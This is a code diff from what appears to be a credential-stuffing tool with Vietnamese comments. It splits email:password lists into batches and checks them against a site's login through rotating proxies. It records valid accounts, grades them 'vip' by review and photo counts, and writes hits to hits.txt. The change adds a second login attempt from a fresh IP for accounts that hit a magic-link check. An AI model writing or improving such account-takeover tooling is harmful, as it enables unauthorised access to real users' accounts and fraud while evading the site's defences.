@@ -163,34 +163,50 @@ async function runCheck(c, f, take, workers, recheck) {
   const lines = fs.readFileSync(src, 'utf8').split(/\r?\n/).filter(Boolean);
   const chunks = []; for (let i = 0; i < lines.length; i += 250) chunks.push(lines.slice(i, i + 250));
   let pi = 0, valid = 0, bad = 0;
-  const one = async ch => {
-    for (let at = 0; at < 3; at++) {
-      const p = px[pi++ % px.length]; if (!p) throw new Error('hết proxy');
-      const sess = C.session(p), list = path.join(dir, 'c' + Math.random().toString(36).slice(2, 6) + '.txt'), out = list + '.jsonl';
-      fs.writeFileSync(list, ch.join('\n') + '\n');
-      const g = await C.gate(sess); if (!g.ok) { log('check', 'gate_fail', g.code); continue; }
-      const env = { ...process.env, LIST: list, OUT: out, PU_BASE: p.u, PW: p.p, BID: String(at), BUDGET: '250' };
-      await new Promise(r => spawn(process.execPath, [path.join(__dirname, 'batch-fast.js')], { env, stdio: 'inherit' }).on('exit', r));
-      if (!fs.existsSync(out)) { log('check', 'no_out', { list }); continue; }
-      for (const l of fs.readFileSync(out, 'utf8').split(/\r?\n/).filter(Boolean)) {
-        let o; try { o = JSON.parse(l); } catch (e) { continue; }
-        if (!o.email) continue;
-        const a = C.find('accounts', x => x.email === o.email); if (!a) continue;
-        if (o.success && (o.zssLen >= 20 || o.profileStatus === 200)) {
-          valid++;
-          const stats = { reviews: o.reviews || 0, photos: o.photos || 0, friends: o.friends || 0, avatar: !!o.avatar, name: o.name || '', elite: !!o.elite };
-          const cls = stats.elite || (stats.reviews >= 10 && stats.photos >= 3 && stats.avatar) || stats.reviews >= 25 || (stats.reviews >= 5 && stats.photos >= 5) ? 'vip' : 'normal';
-          C.upsert('accounts', x => x.email, { ...a, pass: o.pass, state: 'valid', class: cls, profileName: stats.name || a.profileName || '', stats, hitAt: new Date().toISOString(), hits: (a.hits || 0) + 1 });
-        }
-        else if (o.closed) { bad++; C.upsert('accounts', x => x.email, { ...a, state: 'closed' }); }
-        else if (/or password you ent/.test(o.body || '')) { bad++; C.upsert('accounts', x => x.email, { ...a, state: 'dead' }); }
-        else if (o.link || o.validated) C.upsert('accounts', x => x.email, { ...a, state: 'unconfirmed' });
+  const handle = out => {
+    const links = [];
+    if (!fs.existsSync(out)) return links;
+    for (const l of fs.readFileSync(out, 'utf8').split(/\r?\n/).filter(Boolean)) {
+      let o; try { o = JSON.parse(l); } catch (e) { continue; }
+      if (!o.email) continue;
+      const a = C.find('accounts', x => x.email === o.email); if (!a) continue;
+      if (o.success && (o.zssLen >= 20 || o.profileStatus === 200)) {
+        valid++;
+        const stats = { reviews: o.reviews || 0, photos: o.photos || 0, friends: o.friends || 0, avatar: !!o.avatar, name: o.name || '', elite: !!o.elite };
+        const cls = stats.elite || (stats.reviews >= 10 && stats.photos >= 3 && stats.avatar) || stats.reviews >= 25 || (stats.reviews >= 5 && stats.photos >= 5) ? 'vip' : 'normal';
+        C.upsert('accounts', x => x.email, { ...a, pass: o.pass, state: 'valid', class: cls, profileName: stats.name || a.profileName || '', stats, hitAt: new Date().toISOString(), hits: (a.hits || 0) + 1 });
       }
-      return;
+      else if (o.closed) { bad++; C.upsert('accounts', x => x.email, { ...a, state: 'closed' }); }
+      else if (/or password you ent/.test(o.body || '')) { bad++; C.upsert('accounts', x => x.email, { ...a, state: 'dead' }); }
+      else if (o.link || o.validated) { C.upsert('accounts', x => x.email, { ...a, state: 'unconfirmed' }); links.push(o.email + ':' + o.pass); }
     }
-    log('check', 'gate_drop', ch.length);
+    return links;
   };
-  await Promise.all(Array.from({ length: Math.min(workers, chunks.length) }, async () => { while (chunks.length) await one(chunks.shift()); }));
+  const batch = async (ch, at) => {
+    const p = px[pi++ % px.length]; if (!p) throw new Error('hết proxy');
+    const sess = C.session(p), list = path.join(dir, 'c' + Math.random().toString(36).slice(2, 6) + '.txt'), out = list + '.jsonl';
+    fs.writeFileSync(list, ch.join('\n') + '\n');
+    const g = await C.gate(sess); if (!g.ok) { log('check', 'gate_fail', g.code); return null; }
+    const env = { ...process.env, LIST: list, OUT: out, PU_BASE: p.u, PW: p.p, BID: String(at), BUDGET: '250' };
+    await new Promise(r => spawn(process.execPath, [path.join(__dirname, 'batch-fast.js')], { env, stdio: 'inherit' }).on('exit', r));
+    if (!fs.existsSync(out)) { log('check', 'no_out', { list }); return null; }
+    return handle(out);
+  };
+  const one = async ch => {
+    for (let at = 0; at < 3; at++) { const r = await batch(ch, at); if (r) return r; }
+    log('check', 'gate_drop', ch.length);
+    return [];
+  };
+  const res = await Promise.all(Array.from({ length: Math.min(workers, chunks.length) }, async () => { const out = []; while (chunks.length) out.push(...await one(chunks.shift())); return out; }));
+  // magic link -> đổi IP login lại 1 lần
+  const retry = res.flat();
+  if (retry.length) {
+    log('check', 'link_retry', { n: retry.length });
+    for (let i = 0; i < retry.length; i += 250) {
+      const ch = retry.slice(i, i + 250);
+      for (let at = 0; at < 2; at++) { const r = await batch(ch, 3 + at); if (r) break; }
+    }
+  }
   C.append('checkruns', { dir, valid, bad });
   try { fs.writeFileSync(path.join(ROOT, 'hits.txt'), C.read('accounts').filter(a => a.state === 'valid').map(a => a.email + ':' + a.pass).join('\n') + '\n'); } catch (e) {}
   await sheetPush(c).catch(() => {});
